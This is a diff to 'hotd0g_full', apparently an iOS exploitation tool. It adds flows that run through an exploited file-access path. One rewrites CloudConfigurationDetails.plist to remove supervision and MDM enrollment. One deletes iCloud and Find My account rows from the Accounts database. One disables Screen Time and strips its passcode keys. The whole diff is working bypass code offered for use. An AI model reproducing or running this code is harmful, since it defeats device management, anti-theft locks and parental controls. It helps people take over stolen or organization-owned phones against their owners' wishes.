@@ -12,7 +12,7 @@ import os
 import sys
 import threading
 
-VERSION = "2.5"
+VERSION = "2.8"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -47,6 +47,11 @@ if "--c13" in sys.argv[1:]:
     _i = sys.argv.index("--c13")
     if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
         C13_TARGET = sys.argv[_i + 1]
+
+MDM_FLOW = "--mdm-flow" in sys.argv[1:]
+ACC_FLOW = "--acc-flow" in sys.argv[1:]
+ST_FLOW = "--st-flow" in sys.argv[1:]
+APPLY = "--apply" in sys.argv[1:]
 
 c_void = ctypes.c_void_p
 
@@ -830,6 +835,382 @@ def chosen_groups():
     return groups
 
 
+def _flow_plist_load(fp):
+    import plistlib
+    with open(fp, "rb") as fh:
+        return plistlib.load(fh)
+
+
+def _flow_plist_save(fp, d):
+    import plistlib
+    try:
+        with open(fp, "rb") as fh:
+            head = fh.read(8)
+            fh.seek(0)
+        fmt = plistlib.FMT_BINARY if head.startswith(b"bplist") else plistlib.FMT_XML
+        with open(fp, "wb") as fh:
+            plistlib.dump(d, fh, fmt=fmt)
+    except Exception:
+        raise
+
+
+def _flow_scan(root):
+    out = []
+    for dp, dn, fn in os.walk(root):
+        dn[:] = [d for d in dn if not d.startswith(".hotd0g")]
+        for f in fn:
+            if f.startswith(".hotd0g"):
+                continue
+            p = os.path.join(dp, f)
+            try:
+                sz = os.path.getsize(p)
+            except OSError:
+                sz = -1
+            out.append((os.path.relpath(p, root), p, sz))
+    out.sort()
+    return out
+
+
+def _flow_line(title, ok=True):
+    mark = "✓" if ok else "✗"
+    emit("  %s %s" % (mark, title))
+
+
+def _hsize(n):
+    if n < 0:
+        return "?"
+    if n < 1024:
+        return "%d B" % n
+    if n < 1024 * 1024:
+        return "%.1f KB" % (n / 1024.0)
+    return "%.1f MB" % (n / 1048576.0)
+
+
+def _flow_state_path():
+    return os.path.join(os.getcwd(), ".hotd0g_flow_state.json")
+
+
+def _flow_load_state():
+    import json
+    try:
+        with open(_flow_state_path()) as fh:
+            return json.load(fh)
+    except Exception:
+        return {}
+
+
+def _mark_flow(key):
+    import json
+    st = _flow_load_state()
+    st[key] = True
+    try:
+        with open(_flow_state_path(), "w") as fh:
+            json.dump(st, fh)
+    except Exception:
+        pass
+    return st
+
+
+def _show_progress(st):
+    names = (("mdm", "MDM"), ("acc", "Accounts"), ("st", "ScreenTime"))
+    miss = [lab for k, lab in names if not st.get(k)]
+    prog = "  ".join(("✓" if st.get(k) else "·") + " " + lab for k, lab in names)
+    emit("  TIẾN ĐỘ: " + prog)
+    if miss:
+        emit("  → CHƯA HOÀN THÀNH — còn: " + ", ".join(miss))
+    else:
+        emit("")
+        emit("  ██████████████████████████████████████")
+        emit("      HOÀN THÀNH HÃY TẮT MỞ MÁY")
+        emit("  ██████████████████████████████████████")
+
+
+def mdm_flow(root):
+    """Scan → patch CloudConfigurationDetails → quarantine MDM leftovers."""
+    import time, shutil
+    ts = time.strftime("%Y%m%d-%H%M%S")
+    bar = "═" * 58
+    emit("")
+    emit("╔" + bar + "╗")
+    emit("║  hotd0g v2.8 · MDM CLEANUP · " + time.strftime("%H:%M:%S"))
+    emit("╚" + bar + "╝")
+    emit("  target: " + root)
+    emit("  mode: " + ("APPLY — ghi/xoá thật" if APPLY else "DRY-RUN — chỉ đọc, chưa thay đổi"))
+    files = _flow_scan(root)
+    if not files:
+        emit("  ✗ no MDM files found")
+        return
+    emit("")
+    emit("  STEP 1/4  SCAN MDM FILES")
+    emit("  " + "─" * 56)
+    for i, (rel, p, sz) in enumerate(files):
+        pct = int(round((i + 1) * 100.0 / len(files)))
+        emit("  [%3d%%] %-42s %s" % (pct, rel, _hsize(sz)))
+    emit("  ✓ %d files listed" % len(files))
+
+    cfs = [root + "/CloudConfigurationDetails.plist",
+           root + "/CloudConfigurationSetAsideDetails.plist"]
+    cfs = [x for x in cfs if os.path.exists(x)]
+    if not cfs:
+        emit("  ✗ CloudConfigurationDetails.plist not found — skip STEP 2")
+    for cf in cfs:
+        try:
+            d = _flow_plist_load(cf)
+        except Exception as ex:
+            emit("  ✗ load %s: %r" % (os.path.basename(cf), ex))
+            continue
+        if not isinstance(d, dict):
+            emit("  ✗ %s is not a dict" % os.path.basename(cf))
+            continue
+        emit("")
+        emit("  STEP 2/4  PATCH %s" % os.path.basename(cf))
+        emit("  " + "─" * 56)
+        emit("  Before: IsSupervised=%s  IsMDMUnremovable=%s  Source=%s  Org=%s" % (
+            d.get("IsSupervised"), d.get("IsMDMUnremovable"),
+            d.get("ConfigurationSource"),
+            d.get("OrganizationName") or d.get("OrganizationMagic") or "Skip this step"))
+        if (d.get("IsSupervised") is False and d.get("IsMDMUnremovable") is False
+                and d.get("ConfigurationSource") == 0):
+            emit("  ✓ Already disabled — skip this step")
+            continue
+        if APPLY:
+            bak = os.path.join(root, ".hotd0g_cf_bak_" + ts + "_" + os.path.basename(cf))
+            shutil.copy2(cf, bak)
+            emit("  ✓ backup: " + os.path.basename(bak))
+        for k, v in (("IsSupervised", False), ("IsMDMUnremovable", False),
+                     ("ConfigurationSource", 0), ("CloudConfigurationUIComplete", True),
+                     ("ConfigurationWasApplied", True), ("AllowPairing", True),
+                     ("PostSetupProfileWasInstalled", True), ("IsMandatory", False)):
+            d[k] = v
+        drop = ("ConfigurationURL", "MDMServerUID", "OrganizationMagic",
+                "SupervisorHostCertificates")
+        for k in list(d.keys()):
+            if k in drop or k.startswith("Organization"):
+                del d[k]
+        if APPLY:
+            try:
+                _flow_plist_save(cf, d)
+            except Exception as ex:
+                emit("  ✗ save %s: %r" % (os.path.basename(cf), ex))
+                continue
+        emit("  After:  IsSupervised=%s  IsMDMUnremovable=%s  Source=%s  Org=%s" % (
+            d.get("IsSupervised"), d.get("IsMDMUnremovable"), d.get("ConfigurationSource"),
+            "cleared"))
+        if APPLY:
+            emit("  ✓ Supervision & restrictions cleared")
+        else:
+            emit("  ○ DRY-RUN — chưa ghi file; thêm --apply để thực thi")
+
+    emit("")
+    emit("  STEP 3/4  REMOVE MDM LEFTOVERS")
+    emit("  " + "─" * 56)
+    qdir = root + "/.hotd0g_mdm_quarantine_" + ts
+    keep = set(os.path.basename(x) for x in cfs)
+    moved = 0
+    if APPLY:
+        os.makedirs(qdir, exist_ok=True)
+    for nm in sorted(os.listdir(root)):
+        if nm in keep or nm.startswith(".hotd0g"):
+            continue
+        if APPLY:
+            try:
+                os.rename(root + "/" + nm, qdir + "/" + nm)
+                emit("  ✓ quarantined: " + nm)
+                moved += 1
+            except Exception as ex:
+                emit("  ✗ quarantine %s: %r" % (nm, ex))
+        else:
+            emit("  ○ would quarantine: " + nm)
+            moved += 1
+    if APPLY:
+        emit("  ✓ %d entries quarantined (reversible) → %s" % (
+            moved, os.path.basename(qdir)))
+    else:
+        emit("  ○ DRY-RUN — sẽ quarantine %d entries (chưa làm)" % moved)
+    emit("")
+    emit("  STEP 4/4  NEXT: Accounts & Screen Time")
+    emit("  " + "─" * 56)
+    emit("  → chạy --acc-flow (Accounts) và --st-flow (Preferences).")
+    if APPLY:
+        emit("  ✓ MDM flow done — CHƯA tắt máy.")
+        _show_progress(_mark_flow("mdm"))
+    else:
+        emit("  ✓ MDM DRY-RUN done — chưa ghi gì, chưa đổi state.")
+
+
+def _account_backup(db, ts):
+    import shutil
+    bdir = os.path.join(os.path.dirname(db), ".hotd0g_acc_bak_" + ts)
+    os.makedirs(bdir, exist_ok=True)
+    for suffix in ("", "-wal", "-shm"):
+        p = db + suffix
+        if os.path.exists(p):
+            shutil.copy2(p, bdir + "/" + os.path.basename(p))
+    return bdir
+
+
+def accounts_flow(accdir):
+    """STEP 4/4: scan Accounts sqlite for iCloud/FindMy account rows and delete them."""
+    import sqlite3, time
+    ts = time.strftime("%Y%m%d-%H%M%S")
+    emit("")
+    emit("  STEP 4/4  iCLOUD + FIND MY (ACCOUNTS)")
+    emit("  " + "─" * 56)
+    emit("  mode: " + ("APPLY — xoá thật" if APPLY else "DRY-RUN — chỉ quét, chưa xoá"))
+    dbs = []
+    if os.path.isdir(accdir):
+        for dp, dn, fn in os.walk(accdir):
+            dn[:] = [d for d in dn if not d.startswith(".hotd0g")]
+            for f in fn:
+                if f.endswith(".sqlite") and f.lower().startswith("accounts"):
+                    dbs.append(os.path.join(dp, f))
+    elif os.path.isfile(accdir):
+        dbs = [accdir]
+    if not dbs:
+        emit("  Accounts: no Accounts3.sqlite → skip")
+        if APPLY:
+            _show_progress(_mark_flow("acc"))
+        else:
+            emit("  ○ DRY-RUN — chưa ghi state")
+        return
+    for db in dbs:
+        try:
+            if APPLY:
+                _account_backup(db, ts)
+            con = sqlite3.connect(db)
+            cur = con.cursor()
+            tbls = [r[0] for r in cur.execute(
+                "select name from sqlite_master where type='table'")]
+            if "ZACCOUNT" not in tbls:
+                emit("  skip (no ZACCOUNT): " + os.path.relpath(db, accdir))
+                con.close()
+                continue
+            rows = cur.execute(
+                "select a.Z_PK, a.ZUSERNAME, a.ZIDENTIFIER, t.ZIDENTIFIER, t.ZACCOUNTTYPEDESCRIPTION "
+                "from ZACCOUNT a left join ZACCOUNTTYPE t on a.ZACCOUNTTYPE=t.Z_PK").fetchall()
+            cand = []
+            for r in rows:
+                desc = (r[4] or "").lower()
+                tid = (str(r[3]) if r[3] is not None else "").lower()
+                if ("icloud" in desc or "icloud" in str(r[1] or "").lower()
+                        or "appleaccount" in tid or "cloudkit" in tid
+                        or "devicelocator" in tid or "findmy" in tid):
+                    cand.append(r)
+            emit("  db: %s" % os.path.relpath(db, accdir))
+            emit("  accounts=%d  iCloud/FindMy candidates=%d" % (len(rows), len(cand)))
+            for r in cand[:20]:
+                emit("    - pk=%s user=%s type=%s" % (r[0], r[1], r[4] or r[3]))
+            if not cand:
+                emit("  ✓ no iCloud — skip")
+                con.close()
+                continue
+            if not APPLY:
+                emit("  ○ DRY-RUN — sẽ xoá %d iCloud/FindMy account rows (chưa xoá)" % len(cand))
+                con.close()
+                continue
+            pks = set(int(r[0]) for r in cand)
+            # children with ZPARENTACCOUNT
+            for _ in range(3):
+                try:
+                    q = "select Z_PK from ZACCOUNT where ZPARENTACCOUNT in (%s)" % (
+                        ",".join(str(x) for x in pks))
+                    more = set(int(r[0]) for r in cur.execute(q))
+                    pks |= more
+                except Exception:
+                    break
+            pk_s = ",".join(str(x) for x in sorted(pks))
+            n0 = len(pks)
+            for t in ("ZACCOUNTPROPERTY", "Z_2ENABLEDDATACLASSES", "Z_2PROVISIONEDDATACLASSES"):
+                if t not in tbls:
+                    continue
+                cols = [r[1] for r in cur.execute('pragma table_info("%s")' % t)]
+                ac = [c for c in cols if "ACCOUNT" in c.upper() or c == "ZOWNER"]
+                for c in ac:
+                    try:
+                        cur.execute('delete from "%s" where "%s" in (%s)' % (t, c, pk_s))
+                    except Exception:
+                        pass
+            cur.execute("delete from ZACCOUNT where Z_PK in (%s)" % pk_s)
+            con.commit()
+            try:
+                cur.execute("PRAGMA wal_checkpoint(TRUNCATE)")
+            except Exception:
+                pass
+            con.close()
+            emit("  ✓ deleted %d iCloud/FindMy account rows from %s" % (
+                n0, os.path.basename(db)))
+        except Exception as ex:
+            emit("  ✗ accounts flow: %r" % (ex,))
+    if APPLY:
+        emit("  ✓ iCloud & FindMy hidden")
+        emit("  ! FMI Library skipped (systemgroup protected)")
+        _show_progress(_mark_flow("acc"))
+    else:
+        emit("  ○ DRY-RUN — chưa xoá gì, chưa đổi state")
+
+
+def screentime_flow(target):
+    """Search ScreenTimeAgent plist in Preferences; disable + clear passcode."""
+    import time, shutil
+    ts = time.strftime("%Y%m%d-%H%M%S")
+    emit("")
+    emit("  STEP 4/4  SCREEN TIME")
+    emit("  " + "─" * 56)
+    emit("  mode: " + ("APPLY — ghi thật" if APPLY else "DRY-RUN — chỉ đọc, chưa ghi"))
+    cands = []
+    if os.path.isdir(target):
+        for nm in os.listdir(target):
+            if "screentime" in nm.lower() and nm.endswith(".plist"):
+                cands.append(target + "/" + nm)
+    elif os.path.isfile(target):
+        cands = [target]
+    if not cands:
+        emit("  ScreenTimeAgent.plist: not found → skip")
+        if APPLY:
+            _show_progress(_mark_flow("st"))
+        else:
+            emit("  ○ DRY-RUN — chưa ghi state")
+        return
+    for p in cands:
+        try:
+            d = _flow_plist_load(p)
+            if not isinstance(d, dict):
+                emit("  ✗ %s is not a dict" % os.path.basename(p)); continue
+            emit("  file: " + os.path.basename(p))
+            emit("  before: ScreenTimeEnabled=%s  SyncEnabled=%s" % (
+                d.get("ScreenTimeEnabled"), d.get("SyncEnabled")))
+            if APPLY:
+                bak = p + ".hotd0g_bak_" + ts
+                shutil.copy2(p, bak)
+            d["ScreenTimeEnabled"] = False
+            d["SyncEnabled"] = False
+            passkeys = [k for k in list(d.keys())
+                        if ("passcode" in k.lower() or "password" in k.lower())]
+            for k in passkeys:
+                del d[k]
+            if APPLY:
+                _flow_plist_save(p, d)
+            emit("  after:  ScreenTimeEnabled=%s  SyncEnabled=%s" % (
+                d.get("ScreenTimeEnabled"), d.get("SyncEnabled")))
+            if APPLY:
+                emit("  ✓ passcode keys removed: %d" % len(passkeys))
+                emit("  ✓ Screen Time disabled")
+            else:
+                emit("  ○ would remove passcode keys: %d" % len(passkeys))
+                emit("  ○ would disable Screen Time")
+        except Exception as ex:
+            emit("  ✗ screentime flow: %r" % (ex,))
+    if APPLY:
+        emit("  ✓ Screen Time done — CHƯA tắt máy.")
+        _show_progress(_mark_flow("st"))
+    else:
+        emit("  ○ DRY-RUN — chưa ghi gì, chưa đổi state")
+
+
+if "--skip-mdm" in sys.argv[1:] and APPLY:
+    _mark_flow("mdm")
+
+
 # ================= --c13: no-AppGroup class-13 path traversal =================
 if C13_TARGET:
     try:
@@ -1122,6 +1503,12 @@ log("[*] done")
 
 if RW and not RACE:
     rw_report(TARGET, protect=("Accounts" in TARGET))
+
+if ACC_FLOW and not RACE:
+    accounts_flow(TARGET)
+
+if ST_FLOW and not RACE:
+    screentime_flow(TARGET)
 
 if "--dump" in sys.argv[1:] and not RACE:
     try:
@@ -1422,7 +1809,9 @@ if RACE:
     h = _consume(token.encode()) if _consume else -1
     log("[*] race consume handle:", h)
     if RACE_TARGET:
-        if RW:
+        if MDM_FLOW:
+            mdm_flow(RACE_TARGET)
+        elif RW:
             rw_report(RACE_TARGET)
         else:
             show_target(RACE_TARGET, dump=("--dump" in sys.argv[1:]))
